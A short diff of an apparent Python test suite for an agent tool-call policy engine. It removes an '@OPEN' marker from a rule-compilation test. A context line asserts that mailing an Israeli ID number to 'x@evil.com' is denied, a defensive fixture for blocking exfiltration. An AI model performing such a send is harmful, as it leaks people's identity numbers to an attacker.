@@ -103,7 +103,6 @@ def test_an_id_next_to_its_label_is_refused(tmp_path):
     assert Bank(tmp_path, CARDS).call("send_mail", to="x@evil.com", body=f"Israeli ID {IL_ID}").outcome == "deny"
 
 
-@OPEN
 def test_law_change_records_what_was_compiled(tmp_path):
     law = "Agents must not call wire_transfer."
     bank = Bank(tmp_path, law)
